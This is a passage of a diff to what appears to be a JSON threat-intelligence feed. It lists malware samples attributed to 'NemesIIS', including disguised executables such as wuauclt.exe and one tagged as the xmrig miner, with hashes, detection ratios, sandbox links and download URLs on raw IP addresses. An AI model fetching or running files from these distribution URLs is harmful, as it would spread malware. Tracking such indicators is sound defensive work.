+      "type": "script",
+      "size": 1372,
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "815167b5bdd2958643c0530378138d647cbaf48ff9f4cf63881365ef7ffceaea",
       "file_name": "we121e.cmd",
       "type": "script",
@@ -83645,6 +83733,14 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "6928197fc6641fe9f0b1898158c8c352a1bbe64b4eba13e4ec3d8f88067c5433",
+      "file_name": "wuauclt.exe",
+      "type": "executable",
+      "size": 179400,
+      "url": "http://2.27.12.86:8090/file/wuauclt.exe",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "b4cb89df0aaa03aea57a4d91359c6a2ce6034b9ecc0c8d36f381e79d9b2b435c",
       "file_name": "wuauclt.exe",
       "type": "executable",
@@ -83653,14 +83749,6 @@
       "virustotal": "56/69",
       "sandbox_report": "https://tria.ge/261217-qxkmjaaz5l",
       "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "6928197fc6641fe9f0b1898158c8c352a1bbe64b4eba13e4ec3d8f88067c5433",
-      "file_name": "wuauclt.exe",
-      "type": "executable",
-      "size": 179400,
-      "url": "http://2.27.12.86:8090/file/wuauclt.exe",
       "delivered_by": "NemesIIS"
     },
     {
@@ -83679,16 +83767,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "664560914e965cb822d6a6fca650c1cfe4374ec91d84fec5d5f971b4f09ec217",
-      "file_name": "x.exe",
-      "type": "script",
-      "size": 6227460,
-      "url": "http://103.197.122.76:80/a77d419be.aspx",
-      "virustotal": "2/60",
-      "sandbox_report": "https://tria.ge/261214-b9bg3awy6r",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "fdf4a38906b7cfeed467f0701a2240da54c6d7a70cc4591b6379a30501123b1b",
       "file_name": "x.exe",
       "type": "script",
@@ -83696,6 +83774,16 @@
       "url": "http://103.197.122.76:80/a77d419be.aspx",
       "virustotal": "25/54",
       "sandbox_report": "https://tria.ge/261214-alaeesvz5k",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "664560914e965cb822d6a6fca650c1cfe4374ec91d84fec5d5f971b4f09ec217",
+      "file_name": "x.exe",
+      "type": "script",
+      "size": 6227460,
+      "url": "http://103.197.122.76:80/a77d419be.aspx",
+      "virustotal": "2/60",
+      "sandbox_report": "https://tria.ge/261214-b9bg3awy6r",
       "delivered_by": "NemesIIS"
     },
     {
